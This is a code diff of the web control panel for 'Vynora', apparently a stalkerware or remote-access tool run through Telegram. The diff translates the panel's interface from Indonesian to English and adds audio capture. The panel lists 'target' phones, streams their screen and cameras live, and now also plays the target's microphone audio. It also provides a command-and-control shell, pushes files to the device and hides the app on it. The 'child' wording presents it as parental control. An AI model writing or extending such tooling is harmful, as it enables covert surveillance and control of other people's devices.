@@ -2,7 +2,7 @@ const API_BASE = "https://vynora-shadow.vercel.app";
 const tg = window.Telegram.WebApp;
 tg.expand();
 tg.ready();
-tg.setHeaderColor('#050810'); 
+tg.setHeaderColor('#050810');
 
 let peerConnection = null;
 let currentDeviceId = null;
@@ -49,11 +49,11 @@ function initProfile() {
     if (tg.initDataUnsafe && tg.initDataUnsafe.user) {
         const user = tg.initDataUnsafe.user;
         const fullName = user.first_name + (user.last_name ? ' ' + user.last_name : '');
-        
+
         if (nameEl) nameEl.textContent = fullName;
-        if (userEl) userEl.textContent = user.username ? '@' + user.username : 'Tanpa Username';
+        if (userEl) userEl.textContent = user.username ? '@' + user.username : 'No Username';
         if (idEl) idEl.textContent = user.id;
-        
+
         if (photoEl) {
             if (user.photo_url) {
                 photoEl.innerHTML = `<img src="${user.photo_url}" style="width:100%; height:100%; border-radius:14px; object-fit:cover;">`;
@@ -63,7 +63,7 @@ function initProfile() {
         }
     } else {
         if (nameEl) nameEl.textContent = 'Guest User';
-        if (userEl) userEl.textContent = 'Bukan via Telegram';
+        if (userEl) userEl.textContent = 'Not via Telegram';
         if (idEl) idEl.textContent = '-';
     }
 }
@@ -83,7 +83,7 @@ document.querySelectorAll('.nav-item').forEach(btn => {
 
 document.querySelector('.close-sheet').onclick = () => {
     document.getElementById('detail-sheet').classList.add('hidden');
-    document.body.style.overflow = ''; 
+    document.body.style.overflow = '';
 };
 
 // ==========================================
@@ -137,25 +137,25 @@ async function loadDevices(showLoading = true) {
     if (showLoading) renderSkeleton();
     try {
         const res = await fetch(`${API_BASE}/api/devices`, { headers: getHeaders() });
-        if (!res.ok) throw new Error("Gagal memuat perangkat");
+        if (!res.ok) throw new Error("Failed to load devices");
         const data = await res.json();
         currentDevices = data.devices || [];
 
         const online = currentDevices.filter(d => d.status === 'online').length;
-        
+
         document.getElementById('stat-total').textContent = currentDevices.length;
         document.getElementById('stat-online').textContent = online;
         document.getElementById('stat-offline').textContent = currentDevices.length - online;
-        
+
         const badgeEl = document.getElementById('badge-device-count');
         if (badgeEl) badgeEl.textContent = currentDevices.length;
-        
+
         document.getElementById('subtitle').textContent = currentDevices.length === 0
-            ? 'Belum ada target terhubung'
-            : `${online} target aktif dan siaga`;
-            
+            ? 'No devices connected yet'
+            : `${online} active device${online !== 1 ? 's' : ''} online`;
+
         document.getElementById('last-update').textContent =
-            'Sync ' + new Date().toLocaleTimeString('id-ID', { hour: '2-digit', minute: '2-digit' });
+            'Sync ' + new Date().toLocaleTimeString('en-US', { hour: '2-digit', minute: '2-digit' });
 
         const listEl = document.getElementById('device-list');
         listEl.innerHTML = '';
@@ -163,7 +163,7 @@ async function loadDevices(showLoading = true) {
         if (currentDevices.length === 0) {
             listEl.innerHTML = `<div class="empty-state">
                 <span class="material-symbols-rounded">devices_other</span>
-                <p>Belum ada perangkat target yang ditautkan.</p>
+                <p>No target devices linked yet.</p>
             </div>`;
             return;
         }
@@ -172,10 +172,10 @@ async function loadDevices(showLoading = true) {
             const isOnline = device.status === 'online';
             const card = document.createElement('div');
             card.className = 'device-card';
-            
+
             let batteryHtml = `<span class="material-symbols-rounded" style="font-size:12px;">battery_unknown</span> -`;
             const cached = batteryCache[device.device_id];
-            
+
             if (cached && (Date.now() - cached.time < 300000)) {
                 batteryHtml = getBatteryHtml(cached.level);
             } else if (isOnline) {
@@ -188,7 +188,7 @@ async function loadDevices(showLoading = true) {
                     <h3>${escapeHtml(device.device_name)}</h3>
                     <div class="device-meta">
                         <span class="status-dot ${device.status}"></span>
-                        <span style="color: ${isOnline ? 'var(--success)' : 'var(--danger)'}">${isOnline ? 'Terhubung' : 'Offline'}</span>
+                        <span style="color: ${isOnline ? 'var(--success)' : 'var(--danger)'}">${isOnline ? 'Connected' : 'Offline'}</span>
                     </div>
                     ${isOnline ? `
                     <div class="device-tags">
@@ -199,10 +199,10 @@ async function loadDevices(showLoading = true) {
                     ` : ''}
                 </div>
                 <div class="card-actions">
-                    <button class="btn-icon primary" data-action="view" title="Lihat" ${!isOnline ? 'disabled style="opacity:0.4"' : ''}>
+                    <button class="btn-icon primary" data-action="view" title="View" ${!isOnline ? 'disabled style="opacity:0.4"' : ''}>
                         <span class="material-symbols-rounded">play_arrow</span>
                     </button>
-                    <button class="btn-icon danger"  data-action="delete" title="Hapus">
+                    <button class="btn-icon danger" data-action="delete" title="Delete">
                         <span class="material-symbols-rounded">delete</span>
                     </button>
                 </div>`;
@@ -224,35 +224,35 @@ async function loadDevices(showLoading = true) {
 
             card.onclick = (e) => {
                 if(e.target.closest('[data-action="delete"]')) return;
-                if(!isOnline) { toast('Perangkat target sedang offline.', 'error'); return; }
-                
+                if(!isOnline) { toast('Device is offline.', 'error'); return; }
+
                 document.getElementById('detail-name').textContent = device.device_name;
-                
+
                 currentDeviceId = device.device_id;
                 currentSource = device.source || 'screen';
-                
+
                 document.getElementById('detail-sheet').classList.remove('hidden');
-                document.body.style.overflow = 'hidden'; 
+                document.body.style.overflow = 'hidden';
                 try { tg.HapticFeedback.impactOccurred('light'); } catch(e){}
             };
 
-            card.querySelector('[data-action="delete"]').onclick = (e) => { 
-                e.stopPropagation(); 
-                if(confirm('Hapus perangkat target ini?')) {
+            card.querySelector('[data-action="delete"]').onclick = (e) => {
+                e.stopPropagation();
+                if(confirm('Remove this target device?')) {
                     fetch(`${API_BASE}/api/devices/delete`, {
                         method: 'POST', headers: getHeaders(), body: JSON.stringify({ device_id: device.device_id })
                     }).then(res => {
-                        if(res.ok) { 
-                            toast('Perangkat dihapus', 'success'); 
-                            delete batteryCache[device.device_id]; 
+                        if(res.ok) {
+                            toast('Device removed', 'success');
+                            delete batteryCache[device.device_id];
                             localStorage.setItem('vynora_battery', JSON.stringify(batteryCache));
-                            loadDevices(); 
+                            loadDevices();
                         }
-                        else toast('Gagal menghapus', 'error');
+                        else toast('Failed to remove', 'error');
                     });
                 }
             };
-            
+
             listEl.appendChild(card);
         });
     } catch (err) {
@@ -283,11 +283,11 @@ async function sendSilentCommand(deviceId, cmd) {
 // ==========================================
 function logActivity(title, desc, type = 'primary') {
     let logs = JSON.parse(localStorage.getItem('vynora_logs') || '[]');
-    const time = new Date().toLocaleTimeString('id-ID', { hour: '2-digit', minute: '2-digit' });
-    
+    const time = new Date().toLocaleTimeString('en-US', { hour: '2-digit', minute: '2-digit' });
+
     logs.unshift({ title, desc, type, time });
     if (logs.length > 30) logs = logs.slice(0, 30);
-    
+
     localStorage.setItem('vynora_logs', JSON.stringify(logs));
     renderLogs();
 }
@@ -295,15 +295,15 @@ function logActivity(title, desc, type = 'primary') {
 function renderLogs() {
     const list = document.getElementById('activity-list');
     const logs = JSON.parse(localStorage.getItem('vynora_logs') || '[]');
-    
+
     if (logs.length === 0) {
         list.innerHTML = `<div class="empty-state">
             <span class="material-symbols-rounded">history</span>
-            <p>Belum ada aktivitas terekam.</p>
+            <p>No activity recorded yet.</p>
         </div>`;
         return;
     }
-    
+
     list.innerHTML = logs.map(log => `
         <div class="activity-item">
             <div class="act-icon ${log.type}"><span class="material-symbols-rounded">terminal</span></div>
@@ -319,19 +319,19 @@ function renderLogs() {
 function clearLogs() {
     localStorage.removeItem('vynora_logs');
     renderLogs();
-    toast('Log dibersihkan', 'success');
+    toast('Log cleared', 'success');
 }
 
 // ==========================================
-// 6. FITUR MODAL & C2 (ADB SHELL / FILE)
+// 6. MODAL & C2 (ADB SHELL / FILE)
 // ==========================================
 document.getElementById('btn-adb-shell').onclick = () => {
     document.getElementById('detail-sheet').classList.add('hidden');
     document.getElementById('terminal-modal').classList.remove('hidden');
-    document.getElementById('terminal-output').innerHTML = '<div class="term-line">Vynora Shell v1.0 (Ketik perintah di bawah)</div>';
-    
-    document.body.style.overflow = 'hidden'; 
-    
+    document.getElementById('terminal-output').innerHTML = '<div class="term-line">Vynora Shell v1.0 (Type a command below)</div>';
+
+    document.body.style.overflow = 'hidden';
+
     setTimeout(() => {
         document.getElementById('term-input').focus();
         document.getElementById('terminal-output').scrollTop = document.getElementById('terminal-output').scrollHeight;
@@ -340,7 +340,7 @@ document.getElementById('btn-adb-shell').onclick = () => {
 
 document.getElementById('btn-close-terminal').onclick = () => {
     document.getElementById('terminal-modal').classList.add('hidden');
-    document.body.style.overflow = ''; 
+    document.body.style.overflow = '';
 };
 
 window.handleTerminalEnter = (e) => {
@@ -368,13 +368,13 @@ async function executeTerminal() {
     const btnSend = document.getElementById('btn-send-cmd');
     const cmd = input.value.trim();
     if (!cmd) return;
-    
+
     input.disabled = true;
     btnSend.disabled = true;
 
     const out = document.getElementById('terminal-output');
     out.innerHTML += `<div class="term-line"><span class="term-prompt">$</span> ${escapeHtml(cmd)}</div>`;
-    out.innerHTML += `<div class="term-line term-muted" id="loading-cmd">Mengeksekusi...</div>`;
+    out.innerHTML += `<div class="term-line term-muted" id="loading-cmd">Executing...</div>`;
     out.scrollTop = out.scrollHeight;
     input.value = '';
 
@@ -393,25 +393,25 @@ async function executeTerminal() {
 
         const res = await fetch(`${API_BASE}/api/terminal/result/${currentDeviceId}?timeout=10`);
         const data = await res.json();
-        
+
         if(document.getElementById('loading-cmd')) document.getElementById('loading-cmd').remove();
-        
+
         if (data.status === 'success') {
             let cleanOutput = data.output.replace(/^Error:\s*/, '').replace(/\r/g, '');
             if (!cleanOutput || cleanOutput.trim() === "") {
-                cleanOutput = "Perintah dieksekusi, tetapi tidak ada data yang ditemukan.";
+                cleanOutput = "Command executed, but no data was returned.";
             }
             out.innerHTML += `<div class="term-line">${escapeHtml(cleanOutput)}</div>`;
         } else {
             let errorMsg = data.output.replace(/\r/g, '');
-            if (!errorMsg.startsWith("Error") && !errorMsg.startsWith("Gagal")) {
+            if (!errorMsg.startsWith("Error") && !errorMsg.startsWith("Failed")) {
                 errorMsg = "Error: " + errorMsg;
             }
             out.innerHTML += `<div class="term-line term-error">${escapeHtml(errorMsg)}</div>`;
         }
     } catch (e) {
         if(document.getElementById('loading-cmd')) document.getElementById('loading-cmd').remove();
-        out.innerHTML += `<div class="term-line term-error">Gagal terhubung ke server.</div>`;
+        out.innerHTML += `<div class="term-line term-error">Failed to connect to server.</div>`;
     } finally {
         input.disabled = false;
         btnSend.disabled = false;
@@ -434,12 +434,12 @@ window.confirmHideApp = function() {
     closeHideWarning();
     document.getElementById('detail-sheet').classList.add('hidden');
     document.getElementById('terminal-modal').classList.remove('hidden');
-    
-    document.getElementById('terminal-output').innerHTML = '<div class="term-line">Vynora Shell v1.0 (Ketik perintah di bawah)</div>';
+
+    document.getElementById('terminal-output').innerHTML = '<div class="term-line">Vynora Shell v1.0 (Type a command below)</div>';
     runShellCmd('hide_app');
 };
 
-// --- FITUR TRANSFER FILE ---
+// --- FILE TRANSFER ---
 document.getElementById('btn-transfer-file').onclick = () => {
     document.getElementById('detail-sheet').classList.add('hidden');
     document.getElementById('transfer-modal').classList.remove('hidden');
@@ -457,16 +457,16 @@ window.handleFileUpload = function(event) {
     const file = event.target.files[0];
     if (!file) return;
 
-    toast('Membaca file...', 'info');
+    toast('Reading file...', 'info');
     const reader = new FileReader();
-    
+
     reader.onload = async function() {
         const base64Data = reader.result.split(',')[1];
-        
-        toast('Mengirim file ke HP target...', 'info');
-        logActivity('Transfer File', file.name, 'success');
+
+        toast('Sending file to target device...', 'info');
+        logActivity('File Transfer', file.name, 'success');
         document.getElementById('transfer-modal').classList.add('hidden');
-        
+
         try {
             await fetch(`${API_BASE}/api/terminal/send`, {
                 method: 'POST',
@@ -477,16 +477,85 @@ window.handleFileUpload = function(event) {
                     payload: { filename: file.name, data: base64Data }
                 })
             });
-            toast('File berhasil dikirim ke antrean HP target!', 'success');
+            toast('File sent to target device!', 'success');
         } catch(e) {
-            toast('Gagal mengirim file', 'error');
+            toast('Failed to send file', 'error');
         }
     };
     reader.readAsDataURL(file);
 };
 
 // ==========================================
-// 7. WEBRTC VIEWER LOGIC (KONTROL LAYAR)
+// 7. AUDIO CONTROLS
+// ==========================================
+
+function showAudioUnlockOverlay() {
+    // Remove existing overlay first
+    const existing = document.getElementById('audio-unlock-overlay');
+    if (existing) existing.remove();
+
+    const overlay = document.createElement('div');
+    overlay.id = 'audio-unlock-overlay';
+    overlay.className = 'audio-unlock-overlay';
+    overlay.innerHTML = `
+        <div class="audio-unlock-content">
+            <span class="material-symbols-rounded">volume_up</span>
+            <h3>Tap to Enable Audio</h3>
+            <p>Browser blocked autoplay. Tap anywhere to enable sound from the target device.</p>
+        </div>
+    `;
+    overlay.onclick = () => {
+        const videoEl = document.getElementById('remote-video');
+        videoEl.muted = false;
+        videoEl.volume = 1.0;
+        videoEl.play().then(() => {
+            overlay.remove();
+            const icon = document.getElementById('audio-icon');
+            if (icon) icon.textContent = 'volume_up';
+            toast('Audio enabled', 'success');
+        }).catch(e => {
+            console.error('Audio unlock failed:', e);
+            toast('Still blocked. Please check browser permissions.', 'error');
+        });
+    };
+    document.body.appendChild(overlay);
+}
+
+document.getElementById('btn-audio-toggle').onclick = () => {
+    const videoEl = document.getElementById('remote-video');
+    if (!videoEl || !videoEl.srcObject) {
+        toast('No active stream', 'info');
+        return;
+    }
+    videoEl.muted = !videoEl.muted;
+    const icon = document.getElementById('audio-icon');
+    if (icon) icon.textContent = videoEl.muted ? 'volume_off' : 'volume_up';
+    try { tg.HapticFeedback.impactOccurred('light'); } catch(e){}
+    toast(videoEl.muted ? 'Audio muted' : 'Audio enabled', 'info');
+};
+
+// Child-side mic control via signaling (disables mic at source)
+window.muteChildAudio = async function(mute) {
+    if (!currentDeviceId) {
+        toast('No device selected', 'error');
+        return;
+    }
+    const cmd = mute ? 'mute_audio' : 'unmute_audio';
+    try {
+        await fetch(`${API_BASE}/api/signaling/command/${currentDeviceId}`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ command: cmd })
+        });
+        toast(mute ? 'Child microphone disabled' : 'Child microphone enabled', 'success');
+        logActivity('Audio Control', mute ? 'Disabled child mic' : 'Enabled child mic', 'primary');
+    } catch (e) {
+        toast('Failed to send audio command', 'error');
+    }
+};
+
+// ==========================================
+// 8. WEBRTC VIEWER LOGIC
 // ==========================================
 document.getElementById('btn-kontrol-layar').onclick = () => {
     document.getElementById('detail-sheet').classList.add('hidden');
@@ -510,22 +579,28 @@ async function startViewing(deviceId, name, skipReset = false, initialSource = '
     document.getElementById('viewer-view').classList.remove('hidden');
     document.getElementById('bottom-nav').classList.add('hidden');
 
-    logActivity('Live Viewer', `Memulai stream ${initialSource}`, 'success');
+    // Reset audio icon
+    const audioIcon = document.getElementById('audio-icon');
+    if (audioIcon) audioIcon.textContent = 'volume_up';
+
+    logActivity('Live Viewer', `Starting ${initialSource} stream`, 'success');
 
     const loader = document.getElementById('video-loader');
     loader.style.display = 'flex';
     const loaderText = loader.querySelector('span');
-    loaderText.textContent = skipReset ? 'Menghubungkan...' : 'Menyiapkan sesi...';
+    loaderText.textContent = skipReset ? 'Connecting...' : 'Preparing session...';
 
     const videoEl = document.getElementById('remote-video');
     videoEl.srcObject = null;
+    videoEl.muted = false;
+    videoEl.volume = 1.0;
 
     let videoTrackReceived = false;
     const thisSession = { closed: false };
 
     watchdogTimer = setTimeout(() => {
         if (!videoTrackReceived && peerConnection && !thisSession.closed) {
-            toast('Koneksi lambat. Coba matikan Wi-Fi/Data sejenak.', 'error');
+            toast('Connection is slow. Try toggling Wi-Fi/Data.', 'error');
             stopViewing();
         }
         watchdogTimer = null;
@@ -538,7 +613,7 @@ async function startViewing(deviceId, name, skipReset = false, initialSource = '
 
         let offerData = null;
         for (let attempt = 0; attempt < 3; attempt++) {
-            loaderText.textContent = attempt === 0 ? 'Menghubungkan...' : `Menghubungkan (${attempt + 1}/3)...`;
+            loaderText.textContent = attempt === 0 ? 'Connecting...' : `Connecting (${attempt + 1}/3)...`;
             try {
                 const offerRes = await fetch(`${API_BASE}/api/signaling/offer?device_id=${deviceId}&timeout=8`);
                 if (offerRes.ok) {
@@ -548,9 +623,9 @@ async function startViewing(deviceId, name, skipReset = false, initialSource = '
             } catch (e) { }
         }
 
-        if (!offerData) throw new Error("HP target tidak merespons.");
+        if (!offerData) throw new Error("Target device is not responding.");
 
-        loaderText.textContent = 'Menerima video...';
+        loaderText.textContent = 'Receiving stream...';
 
         peerConnection = new RTCPeerConnection({
             iceServers: [
@@ -565,22 +640,44 @@ async function startViewing(deviceId, name, skipReset = false, initialSource = '
             rtcpMuxPolicy: "require", bundlePolicy: "max-bundle"
         });
 
+        // ===== TRACK HANDLING (VIDEO + AUDIO) =====
         peerConnection.ontrack = (event) => {
-            if (videoEl.srcObject !== event.streams[0]) {
+            const stream = event.streams[0];
+            if (!stream) return;
+
+            // Ensure audio is enabled — barge into the stream
+            if (videoEl.srcObject !== stream) {
+                videoEl.srcObject = stream;
+                videoEl.muted = false;
+                videoEl.volume = 1.0;
+
+                videoEl.play().then(() => {
+                    loader.style.display = 'none';
+                }).catch(e => {
+                    console.log("Autoplay blocked:", e);
+                    // Show unlock overlay if audio can't play
+                    showAudioUnlockOverlay();
+                });
+            }
+
+            if (event.track.kind === 'video') {
                 videoTrackReceived = true;
                 if (watchdogTimer) { clearTimeout(watchdogTimer); watchdogTimer = null; }
-                videoEl.srcObject = event.streams[0];
-                videoEl.muted = true;
-                videoEl.play().catch(e => console.log("Autoplay:", e)).finally(() => {
-                    loader.style.display = 'none';
-                });
-                const track = event.streams[0].getVideoTracks()[0];
+                const track = stream.getVideoTracks()[0];
                 if (track) {
                     const s = track.getSettings();
                     const c = document.getElementById('video-container');
                     c.classList.remove('portrait', 'landscape');
                     c.classList.add((s.width || 0) >= (s.height || 0) ? 'landscape' : 'portrait');
                 }
+            } else if (event.track.kind === 'audio') {
+                // Audio track arrived — ensure audio not muted
+                videoEl.muted = false;
+                videoEl.volume = 1.0;
+                if (videoEl.paused) {
+                    videoEl.play().catch(() => showAudioUnlockOverlay());
+                }
+                logActivity('Audio', 'Audio stream connected', 'success');
             }
         };
 
@@ -600,7 +697,7 @@ async function startViewing(deviceId, name, skipReset = false, initialSource = '
             if (peerConnection?.iceConnectionState === 'failed') {
                 if (watchdogTimer) { clearTimeout(watchdogTimer); watchdogTimer = null; }
                 loader.style.display = 'none';
-                toast('Koneksi P2P gagal. Jaringan memblokir TURN.', 'error');
+                toast('P2P connection failed. Network may block TURN.', 'error');
                 stopViewing();
             }
         };
@@ -613,7 +710,7 @@ async function startViewing(deviceId, name, skipReset = false, initialSource = '
             method: 'POST', headers: { 'Content-Type': 'application/json' },
             body: JSON.stringify({ device_id: deviceId, sdp: answer.sdp })
         });
-        if (!ansRes.ok) throw new Error("Gagal mengirim jawaban");
+        if (!ansRes.ok) throw new Error("Failed to send answer");
 
         startIcePolling(deviceId);
     } catch (err) {
@@ -655,16 +752,29 @@ function stopViewing(silent = false) {
     if (iceSlowdownTimer) { clearTimeout(iceSlowdownTimer); iceSlowdownTimer = null; }
     if (watchdogTimer) { clearTimeout(watchdogTimer); watchdogTimer = null; }
     if (peerConnection) { peerConnection.close(); peerConnection = null; }
+
     const videoEl = document.getElementById('remote-video');
-    if (videoEl) { videoEl.pause(); videoEl.srcObject = null; }
+    if (videoEl) {
+        videoEl.pause();
+        videoEl.srcObject = null;
+        videoEl.muted = false;
+        videoEl.volume = 1.0;
+    }
+
+    // Clean up audio overlay & icon
+    const overlay = document.getElementById('audio-unlock-overlay');
+    if (overlay) overlay.remove();
+    const audioIcon = document.getElementById('audio-icon');
+    if (audioIcon) audioIcon.textContent = 'volume_up';
+
     document.getElementById('viewer-view').classList.add('hidden');
     document.getElementById('bottom-nav').classList.remove('hidden');
-    
+
     document.getElementById('floating-term').classList.add('hidden');
-    document.body.style.overflow = ''; 
-    
+    document.body.style.overflow = '';
+
     if (!silent) {
-        logActivity('Live Viewer', 'Sesi dihentikan', 'danger');
+        logActivity('Live Viewer', 'Session ended', 'danger');
         loadDevices(false);
     }
 }
@@ -675,7 +785,7 @@ async function switchSource(mode) {
 
     const devId = currentDeviceId;
     const name = document.getElementById('viewer-title').textContent;
-    const label = mode === 'screen' ? 'Layar' : mode === 'camera_front' ? 'Kamera Depan' : 'Kamera Belakang';
+    const label = mode === 'screen' ? 'Screen' : mode === 'camera_front' ? 'Front Camera' : 'Back Camera';
     const previousSource = currentSource;
 
     switching = true;
@@ -685,7 +795,7 @@ async function switchSource(mode) {
         currentSource = mode;
         const loader = document.getElementById('video-loader');
         loader.style.display = 'flex';
-        loader.querySelector('span').textContent = `Beralih ke ${label}...`;
+        loader.querySelector('span').textContent = `Switching to ${label}...`;
 
         await fetch(`${API_BASE}/api/signaling/command/${devId}`, {
             method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ command: mode })
@@ -696,7 +806,7 @@ async function switchSource(mode) {
     } catch (e) {
         currentSource = previousSource;
         setActiveSourceButton(previousSource);
-        toast('Gagal beralih source', 'error');
+        toast('Failed to switch source', 'error');
     } finally {
         document.querySelectorAll('.source-btn').forEach(b => b.disabled = false);
         switching = false;
@@ -713,7 +823,7 @@ document.getElementById('btn-refresh').onclick = () => { loadDevices(); try { tg
 document.getElementById('btn-pair-new').onclick = () => tg.close();
 
 // ==========================================
-// 8. FLOATING ADB TERMINAL LOGIC
+// 9. FLOATING ADB TERMINAL LOGIC
 // ==========================================
 const fabAdb = document.getElementById('btn-floating-adb');
 const floatingTerm = document.getElementById('floating-term');
@@ -728,7 +838,7 @@ fabAdb.onclick = () => {
         floatingTerm.style.transform = '';
         floatingTerm.style.bottom = '150px';
         floatingTerm.style.left = '5%';
-        
+
         ftInput.focus();
         try { tg.HapticFeedback.impactOccurred('medium'); } catch(e){}
     }
@@ -736,7 +846,7 @@ fabAdb.onclick = () => {
 
 btnCloseFt.onclick = () => {
     floatingTerm.classList.add('hidden');
-    document.body.style.overflow = ''; 
+    document.body.style.overflow = '';
 };
 
 ftInput.addEventListener('focus', () => {
@@ -744,12 +854,12 @@ ftInput.addEventListener('focus', () => {
     if (window.visualViewport) {
         const viewportHeight = window.visualViewport.height;
         const termRect = floatingTerm.getBoundingClientRect();
-        
+
         if (termRect.bottom > viewportHeight) {
             const offset = termRect.bottom - viewportHeight + 20;
             const transformMatrix = new DOMMatrixReadOnly(window.getComputedStyle(floatingTerm).transform);
             let newY = transformMatrix.m42 - offset;
-            
+
             if (transformMatrix.m42 === 0) {
                 floatingTerm.style.bottom = `calc(150px + ${offset}px)`;
             } else {
@@ -768,7 +878,7 @@ async function executeFloatingTerminal() {
     btnFtSend.disabled = true;
 
     ftOutput.innerHTML += `<div class="term-line"><span class="term-prompt">$</span> ${escapeHtml(cmd)}</div>`;
-    ftOutput.innerHTML += `<div class="term-line term-muted" id="ft-loading">Mengeksekusi...</div>`;
+    ftOutput.innerHTML += `<div class="term-line term-muted" id="ft-loading">Executing...</div>`;
     ftOutput.scrollTop = ftOutput.scrollHeight;
     ftInput.value = '';
 
@@ -793,19 +903,19 @@ async function executeFloatingTerminal() {
         if (data.status === 'success') {
             let cleanOutput = data.output.replace(/^Error:\s*/, '').replace(/\r/g, '');
             if (!cleanOutput || cleanOutput.trim() === "") {
-                cleanOutput = "Sukses tanpa output.";
+                cleanOutput = "Success, no output.";
             }
             ftOutput.innerHTML += `<div class="term-line">${escapeHtml(cleanOutput)}</div>`;
         } else {
             let errorMsg = data.output.replace(/\r/g, '');
-            if (!errorMsg.startsWith("Error") && !errorMsg.startsWith("Gagal")) {
+            if (!errorMsg.startsWith("Error") && !errorMsg.startsWith("Failed")) {
                 errorMsg = "Error: " + errorMsg;
             }
             ftOutput.innerHTML += `<div class="term-line term-error">${escapeHtml(errorMsg)}</div>`;
         }
     } catch (e) {
         if(document.getElementById('ft-loading')) document.getElementById('ft-loading').remove();
-        ftOutput.innerHTML += `<div class="term-line term-error">Gagal terhubung ke server.</div>`;
+        ftOutput.innerHTML += `<div class="term-line term-error">Failed to connect to server.</div>`;
     } finally {
         ftInput.disabled = false;
         btnFtSend.disabled = false;
@@ -820,7 +930,7 @@ ftInput.addEventListener('keypress', (e) => {
 btnFtSend.onclick = executeFloatingTerminal;
 
 // ==========================================
-// 9. FITUR DRAG & DROP KOTAK TERMINAL
+// 10. FLOATING TERMINAL DRAG & DROP
 // ==========================================
 let isDragging = false;
 let startX = 0, startY = 0;
@@ -840,10 +950,10 @@ function dragStart(e) {
         floatingTerm.style.left = "0px";
         floatingTerm.style.top = "0px";
         floatingTerm.style.bottom = "auto";
-        
+
         initialTranslateX = rect.left;
         initialTranslateY = rect.top;
-        
+
         floatingTerm.style.transform = `translate3d(${initialTranslateX}px, ${initialTranslateY}px, 0)`;
     } else {
         const transformMatrix = new DOMMatrixReadOnly(window.getComputedStyle(floatingTerm).transform);
@@ -854,8 +964,8 @@ function dragStart(e) {
     isDragging = true;
     startX = e.clientX;
     startY = e.clientY;
-    
-    document.body.style.userSelect = 'none'; 
+
+    document.body.style.userSelect = 'none';
     dragHandle.setPointerCapture(e.pointerId);
 }
 
@@ -871,7 +981,7 @@ function drag(e) {
 
     const maxX = window.innerWidth - floatingTerm.offsetWidth - 10;
     const maxY = (window.visualViewport ? window.visualViewport.height : window.innerHeight) - floatingTerm.offsetHeight - 10;
-    
+
     newX = Math.max(10, Math.min(newX, maxX));
     newY = Math.max(10, Math.min(newY, maxY));
 
@@ -889,9 +999,9 @@ function dragEnd(e) {
 }
 
 // ==========================================
-// 10. INITIALIZATION
+// 11. INITIALIZATION
 // ==========================================
-initProfile(); 
+initProfile();
 renderLogs();
 loadDevices();
 
